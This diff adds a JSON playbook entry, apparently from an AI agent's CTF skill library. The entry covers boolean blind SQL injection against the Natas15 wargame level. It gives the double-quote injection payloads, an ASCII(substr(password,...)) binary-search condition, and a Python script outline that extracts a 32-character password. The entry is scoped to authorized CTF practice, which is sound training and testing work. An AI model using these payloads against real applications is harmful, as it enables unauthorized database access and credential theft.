@@ -1,0 +1,37 @@
+{
+  "id": "web-natas15-blind-sql",
+  "category": "web-sql",
+  "title": "Natas15 盲注：双引号 exists oracle，单脚本二分 32 位口令",
+  "tags": [
+    "web",
+    "natas",
+    "sql",
+    "盲注",
+    "boolean",
+    "mysqli",
+    "substr",
+    "exists"
+  ],
+  "triggers": [
+    "natas15",
+    "check existence",
+    "this user (?:doesn['’]?t )?exist",
+    "array_key_exists\\s*\\(\\s*[\"']username",
+    "mysqli_num_rows",
+    "substr\\s*\\(\\s*password",
+    "password",
+    "username",
+    "mysqli_connect"
+  ],
+  "skill": "sql-injection",
+  "budget": 2,
+  "playbook": [
+    "源码是 username=\"...\" 双引号拼进 `SELECT * from users where username=\"...\"`；页面只有 This user exists / doesn't exist 1 bit；`?debug=1` 回显完整 query",
+    "先验证 oracle：`natas16\" and 1=1#` → exists，`natas16\" and 1=2#` → doesn't exist；不要用单引号、`/**/`、sqlmap",
+    "取字符：`natas16\" and ASCII(substr(password,<pos>,1))><mid>#`；**不要用 `substr(...)>\"m\"` 字符串比较**——默认 collation 大小写不敏感、符号排序也不同，二分会得到错误口令（实测把 z 判成 ~，导致下一关 401）；必须用 ASCII() 整数比较。在**一个 run_python 脚本**里循环 pos=1..32，每个位置对 32..126 二分，POST 后按 `This user exists` 判真，跑完一次性输出",
+    "脚本骨架：`for pos in range(1,33): lo,hi=32,126; while lo<hi: mid=(lo+hi)//2; cond='ASCII(substr(password,%d,1))>%d'%(pos,mid); true=POST(cond) 后看 exists；最后 print 32 位`。必须用 `requests.Session()` 复用连接，run_python 的 timeout 设 240–300（32×7≈224 次请求，30/60/90 秒会超时）；Auth 用 `base64.b64encode(f'{user}:{pw}'.encode()).decode()`，`requests.auth.basic_auth_header` 不存在；每字符 print(..., flush=True)，超时也能看到进度；query 报错先看 debug 回显的完整 query"
+  ],
+  "lesson": "natas15 只有 exists / doesn't exist 的布尔反馈；用双引号闭合 username，再用 ASCII(substr(password,N,1)) 二分（不能用字符串 >，collation 会算错），32 位必须在一个脚本内跑完。",
+  "applicability": "授权 CTF/Natas 中页面只有用户名输入、返回 This user exists / doesn't exist 的盲注题。",
+  "status": "curated"
+}
